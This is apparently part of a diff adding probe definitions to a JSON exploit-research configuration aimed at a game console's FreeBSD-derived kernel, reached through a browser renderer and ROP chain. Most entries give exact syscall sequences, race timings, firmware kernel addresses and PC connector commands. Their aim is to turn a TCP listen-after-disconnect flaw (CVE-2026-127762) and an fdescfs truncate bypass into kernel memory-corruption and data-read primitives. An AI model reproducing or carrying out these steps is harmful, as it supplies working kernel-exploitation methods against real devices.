+   "note": "Cheap sandbox wideners in one pivot. For /, /dev, /system, /app0: open(path, O_RDONLY|O_DIRECTORY=0x20000) then open(path, O_RDONLY|O_CREAT|O_DIRECTORY=0x20200). Normal fail + O_CREAT success = CVE-2026-127746 permission bypass (192.168.1.x). /dev/fd/0 plain open tests whether fdescfs is mounted (CVE-2026-127745 prerequisite). Calls are dumped in order i=0..8; no blocking calls, cannot hang."
+  },
+  {
+   "name": "P89_fdesc_trunc",
+   "rank": 158,
+   "probe": "fdesc_trunc",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "CVE-2026-127745: fdescfs has no VOP_ACCESS in 11.x, so truncate through a read-only fd may succeed. For /tmp/aggr_probe, aggr_probe (cwd) and /data/aggr_probe: create O_RDWR, write ABCDEFGH, close, reopen O_RDONLY (fd 5), truncate(/dev/fd/5, 0), close, reopen, read back. Read-back 8 bytes = not truncated; 0 bytes (rb stays 0xAA) = bug confirmed. Non-destructive (scratch files only), non-blocking."
+  },
+  {
+   "name": "P90_tcp_sa26102",
+   "rank": 159,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33831
+   },
+   "note": "CVE-2026-127762 / FreeBSD-SA-26:102 (fixed 2026-12-02, after 14.00): listen(2) after disconnect recycles the TCP data buffer as the connection queue. Listener 5 on 0.0.0.0:33831, PC connector (tools/tcp_connector.py) connects and queues 8KB, accept -> 8, then shutdown(8,2) and listen(8,1) sequentially. Returns dumped: listen after shutdown = 0 means the state check is missing (11.0 code). Panic/wedge = buffer reuse in progress. spec.stage=race switches to a thr_new child looping listen(8) while the parent shuts down."
+  },
+  {
+   "name": "P91_tcp_peerclose",
+   "rank": 160,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33833,
+    "stage": "peerclose"
+   },
+   "note": "CVE-2026-127762 state-transition test: PC connector connects to 0.0.0.0:33833, sends 8KB, holds 2s then closes. Probe: listener 5, accept -> 8, nanosleep 3s (FIN processed, SS_ISDISCONNECTED set), listen(8,1). If listen returns 0, 11.0s solisten_proto_check accepted a disconnected TCP socket (the SA-26:102 precondition). Panic/wedge = TCP still operating while the buffer became a queue."
+  },
+  {
+   "name": "P92_tcp_finwait2",
+   "rank": 161,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33835,
+    "stage": "finwait2"
+   },
+   "note": "CVE-2026-127762 / SA-26:102 reachable-state test: the inp_flags gate is INP_TIMEWAIT|INP_DROPPED (0x05 in byte inp+0x6f, confirmed in the 13.60 dump), so teardown shapes always fail with EINVAL. FIN_WAIT_2 avoids it: PC connector connects to 0.0.0.0:33835, sends 8KB and KEEPS THE CONNECTION OPEN (no close_after). Probe: listener 5, accept -> 8, shutdown(8,SHUT_WR) sends FIN, nanosleep 2s (peer ACK -> FIN_WAIT_2), shutdown(8,SHUT_RDWR) -> tcp_usrclosed calls soisdisconnected (SS_ISDISCONNECTED=0x2000, inp still alive), then listen(8,1). Vulnerable kernel: listen returns 0 and the socket becomes TCPS_LISTEN with an armed 2MSL timer. Panic/wedge after that = buffer/queue reuse."
+  },
+  {
+   "name": "P93_tcp_finwait2_loop",
+   "rank": 162,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 120,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "finwait2",
+    "settle": 2,
+    "tail": 70
+   },
+   "note": "Deterministic SA-26:102 gate, no PC connector needed (loopback self-connect). socket(5), bind 127.0.0.1:0x8421, listen(5,1), socket(6), nonblocking connect(6) -> EINPROGRESS, settle 2s (handshake ESTABLISHED), shutdown(6,SHUT_WR) (FIN_WAIT_1), settle 2s (peer ACK -> FIN_WAIT_2), shutdown(6,SHUT_RDWR) (tcp_usrclosed >= FIN_WAIT_2 -> soisdisconnected, SS_ISDISCONNECTED, TT_2MSL armed), listen(6,1) = the gate, then nanosleep 70s keeps the process alive through the timer. Expect listen=0 on a vulnerable kernel; a console drop ~60s after the second shutdown = TT_2MSL fired on a live process (corruption signal). No drop is NOT a negative: the timeout is tcp_finwait2_timeout only with fast recycle, else TP_MAXIDLE (~10 min)."
+  },
+  {
+   "name": "P94_tcp_settle_single",
+   "rank": 163,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "settle",
+    "settle": 3
+   },
+   "note": "Arm 1 / falsification test. Same loopback setup as P72 but with a 3s settle after connect, so the connection is firmly ESTABLISHED before a single shutdown(6,SHUT_RDWR) and listen(6). Prediction from the 13.60 code: tcp_usrclosed only calls soisdisconnected at t_state >= FIN_WAIT_2, and after one shutdown the state is FIN_WAIT_1 while SS_ISCONNECTED is still set, so listen returns -1 (EINVAL) and the console must NOT go down. If it still downs, the panic is in the exit/close path, not the listen path."
+  },
+  {
+   "name": "P95_tcp_finwait2_race",
+   "rank": 164,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33837,
+    "stage": "finwait2race"
+   },
+   "note": "The upstream race in FIN_WAIT_2 (commit dbd0f4a71210: tcp_usr_shutdown calls tcp_output after marking disconnected while listen runs). PC connector holds 0.0.0.0:33837 open: tcp_connector.py <console-ip> 33837 8192 900 900 0 5. Probe: listener 5, accept -> 8, shutdown(8,SHUT_WR), 2s (ACK -> FIN_WAIT_2), thr_new child loops listen(8), parent shutdown(8,SHUT_RDWR) -> soisdisconnected + tcp_output, settle. A panic/dump attributable to the concurrent listen is the positive; a clean return without a primitive is a miss."
+  },
+  {
+   "name": "P96_dump6",
+   "rank": 165,
+   "probe": "dump_bisect",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 6
+   },
+   "note": "Return-channel baseline: 6 getpid calls (+ implicit getpid = 7 results). If this dumps POC_DUMP/POC_R*, the channel works now and the failure is length- or sleep-related. If it does not dump, the current chain build broke the dump path regardless of call count."
+  },
+  {
+   "name": "P97_dump9",
+   "rank": 166,
+   "probe": "dump_bisect",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 9
+   },
+   "note": "Return-channel length arm: 9 getpid calls (+ implicit = 10 results), no sleep. Dumps => count is not the limit (then P98 decides whether nanosleep is). Fails => the limit is between 7 and 10 calls."
+  },
+  {
+   "name": "P98_sleep3",
+   "rank": 167,
+   "probe": "dump_bisect",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 4,
+    "sleep": 3
+   },
+   "note": "Return-channel sleep arm: 4 getpid calls with nanosleep(3s) in the middle (+ implicit = 5 results). If P96/P97 dump but this does not, the blocking nanosleep call - not chain length - is what kills the POC dump, and the FIN_WAIT_2 probe must avoid sleeping in the call plan."
+  },
+  {
+   "name": "P99_marker_bisect",
+   "rank": 168,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33839,
+    "stage": "markers",
+    "calls": 8
+   },
+   "note": "Live-visibility bisect over the marker channel. PC connector connects to 0.0.0.0:33839 and holds: python tools\\\\tcp_connector.py <console-ip> 33839 8192 300 300 0 0. Probe: listener 5, accept -> 8, then 8 x (getpid + write 16-byte marker MK<step> on fd 8). The connector prints MARK/MARK_DECODED with timestamps. Last marker printed = last call that ran; the next call is the killer. All 8 markers but no POC_DUMP = the dump path itself is broken."
+  },
+  {
+   "name": "P100_tcp_finwait2_nosleep",
+   "rank": 169,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "finwait2",
+    "settle": 0
+   },
+   "note": "Zero-sleep FIN_WAIT_2 gate. On loopback the peer ACK may be processed synchronously inside shutdown(6,SHUT_WR), so after shutdown(6,SHUT_RDWR) the socket can already be in FIN_WAIT_2 -> soisdisconnected -> listen(6) passes the pre-fix check. Chain: socket(5), bind 127.0.0.1, listen(5,1), socket(6), connect(6), shutdown(6,SHUT_WR), shutdown(6,SHUT_RDWR), listen(6). If listen returns 0, gate proven with no blocking calls. If listen returns -1, the ACK did not complete synchronously and the settle arm (P93) is the right one."
+  },
+  {
+   "name": "P101_finwait2a",
+   "rank": 170,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "finwait2",
+    "settle": 1,
+    "stop": 1
+   },
+   "note": "Bisect arm A: socket(5), bind 127.0.0.1, listen(5,1), socket(6), connect(6), nanosleep 1, shutdown(6,SHUT_WR). Stops before SHUT_RDWR/listen. Dumps => the short FIN_WAIT_1 tail is safe and the hang begins later."
+  },
+  {
+   "name": "P102_finwait2b",
+   "rank": 171,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "finwait2",
+    "settle": 1,
+    "stop": 3
+   },
+   "note": "Bisect arm B: as P101 plus nanosleep 1 and shutdown(6,SHUT_RDWR) (soisdisconnected + TT_2MSL), no listen. Dumps => the disconnect itself is safe; the hang is in listen. Hang/down => soisdisconnected+armed timer is what wedges."
+  },
+  {
+   "name": "P103_finwait2_gate",
+   "rank": 172,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "finwait2",
+    "settle": 1,
+    "stop": 4
+   },
+   "note": "Bisect arm C: full gate (SHUT_WR, settle, SHUT_RDWR, listen(6,1)) with settle 1 and no tail. listen return is the answer; expect 0 on a vulnerable kernel."
+  },
+  {
+   "name": "P104_finwait2_child",
+   "rank": 173,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33841,
+    "stage": "finwait2child",
+    "settle": 2,
+    "wait": 5
+   },
+   "note": "Resumes SA-26:102 after the P76/P101 wedge: the whole FIN_WAIT_2 sequence runs in a thr_new child (normal thread stack) instead of the main ROP plan. PC connector holds the connection open: python tools\\tcp_connector.py <console-ip> 33841 8192 300. Probe: listener 5 on 0.0.0.0:33841, accept -> 8, thr_new child does shutdown(8,SHUT_WR) -> sleep 2s (peer ACK -> FIN_WAIT_2) -> shutdown(8,SHUT_RDWR) -> listen(8,1), storing every return in RES (dumped as PROBE_BUF res: +8 SHUT_WR ret, +24 SHUT_RDWR ret, +40 listen ret). Parent sleeps 5s then the dump runs. Vulnerable kernel: res u40 = 0 (listen accepted a disconnected socket) and the socket becomes a listener with TT_2MSL armed over the queued so_rcv mbufs. Child wedging after RDWR while the dump still arrives localises the corruption to listen; no dump at all means the child took the renderer down."
+  },
+  {
+   "name": "P105_finwait2child_nolisten",
+   "rank": 174,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33843,
+    "stage": "finwait2child",
+    "settle": 2,
+    "wait": 5,
+    "cstop": 5
+   },
+   "note": "Ladder arm 1: identical to P104 but the child stops after shutdown(8,SHUT_RDWR) (no listen). If the dump arrives with res+8=0 and res+24=0, the parent path after thr_new is healthy and the P104 hang is attributable to the child's listen; if no dump, thr_new/nanosleep in the main plan is the problem. Connector: python tools\\tcp_connector.py <console-ip> 33843 8192 300 ... 0 3 (poke oracle now keeps probing after EOF, so a send failure ~2s after connect also proves SHUT_RDWR ran even with no dump)."
+  },
+  {
+   "name": "P106_finwait2child_listenmain",
+   "rank": 175,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33845,
+    "stage": "finwait2child",
+    "settle": 2,
+    "wait": 4,
+    "cstop": 5,
+    "plisten": 1
+   },
+   "note": "Ladder arm 2: child does SHUT_WR, sleep, SHUT_RDWR; the parent then calls listen(8,1) in the main plan followed by getpid. If the dump arrives, read POC_CALL/PROBE_CALL: listen's ret is the gate answer, and getpid running proves listen returned. If the dump does not arrive but the poke oracle dies after the parent listen, listen converted the socket and the wedge is in the return path."
+  },
+  {
+   "name": "P107_finwait2child_nowait",
+   "rank": 176,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33847,
+    "stage": "finwait2child",
+    "settle": 2,
+    "wait": 0
+   },
+   "note": "Ladder arm 3 (dump path): full child sequence but the parent does NOT sleep - thr_new then getpid then chain end. If this dumps, the main chain can return right after thr_new and P104's missing dump is caused by the parent nanosleep or by the child's later work; if this hangs, any thr_new in the main plan breaks the dump (matches P25 history) and the design must not depend on a post-thr_new dump."
+  },
+  {
+   "name": "P108_finwait2child_wait1",
+   "rank": 177,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33849,
+    "stage": "finwait2child",
+    "settle": 2,
+    "wait": 1
+   },
+   "note": "Ladder arm 4: as P107 but the parent sleeps 1s before getpid and chain end (child is still in its 2s settle at that point). Dumps => sleep-after-thr_new is fine and the P104 loss is child-side; hangs => even a short parent sleep breaks the dump."
+  },
+  {
+   "name": "P109_finwait2child_gate2",
+   "rank": 178,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33851,
+    "stage": "finwait2child",
+    "settle": 1,
+    "wait": 2
+   },
+   "note": "Dump-free gate run. The main chain closes the original listener (fd 5) after accept, the child does SHUT_WR -> 1s -> SHUT_RDWR -> listen(8,1), parent sleeps 2s and dumps. Connector: python tools\\tcp_connector.py <console-ip> 33851 8192 1800 1800 0 3 8 - at +8s it opens a SECOND connection to the same port: ok => fd 8 is a real listener (the gate passed even if the dump is lost); refused => listen did not convert the socket. RES sentinels are 0xdead now, so res+40=0 uniquely means listen returned 0, res+40=0xdead... means it never ran."
+  },
+  {
+   "name": "P110_finwait2child_negctl",
+   "rank": 179,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33853,
+    "stage": "finwait2child",
+    "settle": 1,
+    "wait": 2,
+    "cstop": 5
+   },
+   "note": "Negative control for P109: identical, but the child never calls listen. CONNECT2 must be refused and res+40 must stay 0xdead000000000028 - if this arm ever shows CONNECT2 ok, the oracle is invalid (something else is listening on the port)."
+  },
+  {
+   "name": "P111_finwait2child_fast",
+   "rank": 180,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33855,
+    "stage": "finwait2child",
+    "settle": 0.2,
+    "wait": 1
+   },
+   "note": "Same full child sequence as P104 but fast: 200ms settle between SHUT_WR and SHUT_RDWR (a LAN ACK arrives in ms), parent waits only 1s then dumps - the P107/P108-proven reliable shape. res+40 in the dump is listen's return: 0 => the vulnerable kernel accepted a disconnected socket; 0xffffffffffffffff => EINVAL; 0xdead... => listen never ran. Connector: python tools\\tcp_connector.py <console-ip> 33855 8192 300."
+  },
+  {
+   "name": "P112_finwait2child_udp",
+   "rank": 181,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33857,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0
+   },
+   "note": "Dump-independent gate read via UDP telemetry. Main chain: listener 5 on 0.0.0.0:33857, accept -> 8, UDP socket -> 9, close(5). Child: marker -> SHUT_WR -> 0.3s -> SHUT_RDWR -> listen(8,1); after SHUT_WR, SHUT_RDWR and listen it sendto()s the 16-byte record [return value][step tag] to the PC. Parent does not wait (the wait-free chain is the shape that dumps reliably), so the child keeps running after the parent's dump. PC side: python tools\\tcp_connector.py <console-ip> 33857 8192 1800 1800 0 3 and python tools\\udp_oracle.py 33901. UDP tag 0x101 = SHUT_WR ret, 0x103 = SHUT_RDWR ret, 0x105 = listen ret (0 = gate passed, -1 = EINVAL). If no UDP arrives at all, check the dumped socket(udp) return: the fd must be 9."
+  },
+  {
+   "name": "P113_finwait2race2",
+   "rank": 182,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33859,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "race2": true,
+    "accept_at": 10
+   },
+   "note": "The corruption step named by upstream commit dbd0f4a71210, now with the gate proven: child A does SHUT_WR -> 0.3s -> SHUT_RDWR (soisdisconnected releases the socket lock, then tcp_output), child B loops listen(8,1) so it can convert the connection queue in exactly that window while TCP still owns the buffers. PC connector floods data during the race: python tools\\tcp_connector.py <console-ip> 33859 8192 1800 1800 0 0.1 (poke every 100ms keeps segments arriving into so_rcv). UDP telemetry: 0x101 SHUT_WR, 0x103 SHUT_RDWR, and slot 5 is overwritten by every listen in B's loop (0 = at least one listen succeeded mid-race). Expected corruption signals: console panic/drop, or the WebContent process dying while the console stays up; a clean page with all-zero telemetry is a miss (widen the window: more pokes, bigger backlog)."
+  },
+  {
+   "name": "P114_finwait2_noflush_accept",
+   "rank": 183,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 90,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33861,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "after": "accept",
+    "tail": 75
+   },
+   "note": "No-flush conversion: static finding from the 13.60 dump (soshutdown at 0xffffffff8aecadf0): for how != SHUT_WR it calls sorflush(so) (0xffffffff8aecaf00) after tcp_usrclosed, which drains so_rcv - explaining why the earlier SHUT_RDWR arm had an empty aliased queue at accept (-1). This arm disconnects with a SECOND SHUT_WR instead: FIN_WAIT_2 -> tcp_usrclosed -> soisdisconnected (SS_ISDISCONNECTED set) with NO flush, so the PC data mbufs are still in so_rcv when listen(8,1) TAILQ_INITs the accept queue over it. Child A: SHUT_WR, 0.3s settle (peer ACK -> FIN_WAIT_2), SHUT_WR #2, listen(8,1), accept(8,0,0), then parks 75s so the TT_2MSL timer (~60s) fires on a live process. UDP tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x104 pid, 0x105 listen, 0x108 accept. Connector: python tools\\tcp_connector.py <console-ip> 33861 8192 1800 1800 0 1. A panic/drop at ~60s after listen is the timer corrupting the converted socket; accept returning a real fd is direct aliasing."
+  },
+  {
+   "name": "P115_finwait2_noflush_close",
+   "rank": 184,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 90,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33863,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "after": "close",
+    "tail": 75
+   },
+   "note": "Close path on the converted socket. Static findings so far: soshutdown flushes so_rcv for how != SHUT_WR (so the no-flush disconnect is a second SHUT_WR); solisten_proto only writes qlimit + SO_ACCEPTCONN; accept on the converted socket returns -1 even though fd 8 is blocking (fcntl F_GETFL = 2), i.e. an early error, not EWOULDBLOCK. This arm does: SHUT_WR, 0.3s, SHUT_WR, listen(8,1) = 0, close(8). The tcpcb is still a live FIN_WAIT_2-turned-LISTEN connection while the socket is a listener with queued so_rcv mbufs, so the detach path may free the same mbufs twice or treat the queue as a sockbuf. UDP tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x108 close. Connector: python tools\\tcp_connector.py <console-ip> 33863 8192 1800 1800 0 1. A console panic/drop after the close is the kernel-corruption artifact."
+  },
+  {
+   "name": "P116_finwait2_noflush_read",
+   "rank": 185,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 90,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33865,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "after": "read",
+    "tail": 75
+   },
+   "note": "Receive path on the converted socket. read(8, buf, 16) after listen(8,1) = 0: so_rcv.sb_mb still points at the PC 8KB chain, but the low sockbuf fields (aliased by the listen queue head/qlen/qlimit) are listener values. If soreceive trusts sb_cc (aliased) it returns -1/EWOULDBLOCK despite the data; if it trusts sb_mb it copies the data out of the recycled buffer - a direct data-side primitive. UDP tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x108 read return. Connector: python tools\\tcp_connector.py <console-ip> 33865 8192 1800 1800 0 1. A panic inside soreceive is the stronger kernel artifact."
+  },
+  {
+   "name": "P117_finwait2_drain_accept",
+   "rank": 186,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 90,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33867,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "after": "drainaccept",
+    "tail": 75
+   },
+   "note": "Read-then-accept cross-contamination. P116 proved read(8, buf, 16) = 16 on the converted listener (data side live after the union became a listen queue). This arm drains the whole PC 8KB chain through read(8, 8KB) and then calls accept(8). If any accept-queue field aliases a sockbuf field the drain rewrote, accept1 TAILQ checks fail and end in ud2 (kernel panic). UDP tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x108 read, 0x10a accept. Connector: python tools\\tcp_connector.py <console-ip> 33867 8192 1800 1800 0 1."
+  },
+  {
+   "name": "P118_finwait2_2msl_timer",
+   "rank": 187,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 6,
+   "hangs": 2,
+   "timeout": 200,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33869,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 120,
+    "disconnect": "wr",
+    "tail": 150
+   },
+   "note": "2MSL timer on the converted socket. The second SHUT_WR (FIN_WAIT_2 -> soisdisconnected) arms TT_2MSL with tcp_finwait2_timeout (~60s). listen(8,1) then sets tp->t_state = TCPS_LISTEN while the timer stays armed. The parent sleeps 120s so the page is not reloaded before the timer fires, and the child parks 150s: at ~60s the timer runs tcp_timer_2msl on a tp whose socket is a listener with queued mbufs. A console drop during the run is the kernel-corruption artifact (the runner pings at the hang check); a clean dump at 120s with the console up is a negative. Connector: python tools\\tcp_connector.py <console-ip> 33869 8192 600 600 0 1."
+  },
+  {
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "name": "P119_finwait2_race_noflush",
+   "rank": 188,
+   "spec": {
+    "port": 33871,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "loopB": true,
+    "bdelay": 0.25
+   },
+   "note": "Race isolation A: child A does SHUT_WR -> 0.3s -> SHUT_WR (soisdisconnected + tcp_output, NO sorflush); child B loops listen(8,1) from 0.25s so an iteration lands in the tcp_usr_shutdown window; child C reports alive + accept at 2s. Compare with P120 (SHUT_RDWR): if only P120 kills telemetry, the sorflush overlap is the corruption; if P119 also kills, the tcp_output window alone is enough. Connector: python tools\\tcp_connector.py <console-ip> 33871 8192 1800 1800 0 0.1"
+  },
+  {
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "name": "P120_finwait2_race_flush",
+   "rank": 189,
+   "spec": {
+    "port": 33873,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "race2": true,
+    "loopB": true,
+    "bdelay": 0.25
+   },
+   "note": "Race isolation B (control for P119): identical but the disconnect is SHUT_RDWR, i.e. the original P113 shape where so_rcv is flushed (sorflush) while B may be converting the union. Telemetry stops after SHUT_WR in the earlier runs of this shape; this run repeats it with the same bdelay/loop so P119 and P120 differ only in the flush. Connector: python tools\\tcp_connector.py <console-ip> 33873 8192 1800 1800 0 0.1"
+  },
+  {
+   "name": "P121_finwait2_sameport",
+   "rank": 190,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33875,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10
+   },
+   "note": "Same-4-tuple reconnect. After listen(8,1) converts the accepted socket, its inp still holds the old connection's faddr/fport, so a SYN from a DIFFERENT source port is not matched (CONNECT2 timed out in earlier arms). This arm's connector binds a fixed local port, drops the reset first socket at +8s and reconnects from the SAME port, so the SYN matches the converted inp exactly. If the stack then processes it in LISTEN state, syncache/sonewconn queues a socket via TAILQ_INSERT_TAIL(&sol_comp) - a write through tqh_last, which lives in the aliased sockbuf side of the union - and child C's accept(8) at +10s returns it. Connector: python tools\\tcp_connector.py <console-ip> 33875 8192 1800 1800 0 1 8 40000. UDP tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x107 alive at accept_at, 0x108 accept. A panic at the reconnect is the kernel-write artifact."
+  },
+  {
+   "name": "P122_finwait2_rcvtimeo",
+   "rank": 191,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33877,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "rcvtimeo": 3600
+   },
